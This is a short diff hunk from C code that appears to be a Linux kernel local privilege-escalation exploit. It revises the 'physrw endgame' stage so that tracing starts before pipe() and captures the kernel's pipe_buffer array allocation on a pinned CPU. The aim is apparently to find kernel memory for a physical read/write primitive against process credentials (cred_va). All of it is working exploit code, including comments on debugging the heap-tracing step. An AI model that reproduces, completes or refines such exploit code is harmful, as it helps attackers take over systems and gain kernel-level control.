@@ -2770,16 +2770,20 @@ static int run_physrw_endgame(unsigned long long cred_va, int go_fd,
 
     /* Stage the pipe while the trace runs, so both the pipe_buffer array
      * (kcalloc 16 * 40 = 0x280) and the fill page (order-0 alloc) are
-     * recorded on the traced cpu. */
+     * recorded on the traced cpu.  The array is allocated by pipe(2)
+     * itself (alloc_pipe_info), so the window must open BEFORE the pipe
+     * syscall: tracing only around the fill write recorded just the fill
+     * page, and the array scan came back with zero records for this pid. */
     pin(g_cpu);
+    trace_start();
     if (pipe(pfd))
     {
         logf("[-] physrw: pipe failed errno=%d\n", errno);
+        trace_stop();
         return -1;
     }
     w.rfd = pfd[0];
     w.wfd = pfd[1];
-    trace_start();
     if (write(w.wfd, w.magic, PHYSRW_FILL) != PHYSRW_FILL)
     {
         logf("[-] physrw: fill write failed errno=%d\n", errno);
